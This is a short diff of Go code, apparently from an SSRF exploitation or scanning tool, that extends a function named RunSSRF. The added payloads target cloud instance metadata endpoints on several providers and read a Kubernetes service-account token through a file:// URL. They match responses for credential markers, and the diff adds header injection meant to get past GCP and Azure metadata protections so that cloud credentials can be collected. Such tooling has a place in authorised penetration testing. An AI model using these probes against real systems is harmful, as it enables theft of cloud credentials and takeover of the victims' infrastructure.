@@ -138,10 +138,21 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		{"meta_gcp", "http://metadata.google.internal/computeMetadata/v1/", []string{"computeMetadata", "instance"}},
 		{"meta_azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", []string{"subscriptionId", `"compute"`}},
 		{"meta_alibaba", "http://100.100.100.200/latest/meta-data/", []string{"instance-id", "ram/security-credentials", "owner-account-id"}},
+		{"meta_tencent", "http://metadata.tencentyun.com/latest/meta-data/", []string{"instance-id", "cam/security-credentials"}},
+		{"meta_huawei", "http://169.254.169.254/openstack/latest/meta_data.json", []string{"uuid", "availability_zone", "securitykey"}},
+		{"meta_oracle", "http://169.254.169.254/opc/v2/instance/", []string{"compartmentId", "canonicalRegionName"}},
+		{"meta_digitalocean", "http://169.254.169.254/metadata/v1.json", []string{"droplet_id", "floating_ip"}},
+		{"meta_k8s", "file:///var/run/secrets/kubernetes.io/serviceaccount/token", []string{"eyJ"}},
 	}
 	var creds []CloudCredentials
 	for _, mp := range metaProbes {
-		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, mp.value, spec)
+		probeSpec := spec
+		if mp.name == "meta_gcp" {
+			probeSpec = withBypassHeaders(spec, map[string]string{"Metadata-Flavor": "Google"})
+		} else if mp.name == "meta_azure" {
+			probeSpec = withBypassHeaders(spec, map[string]string{"Metadata": "true"})
+		}
+		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, mp.value, probeSpec)
 		if st == http.StatusTooManyRequests {
 			rateLimited = true
 		}
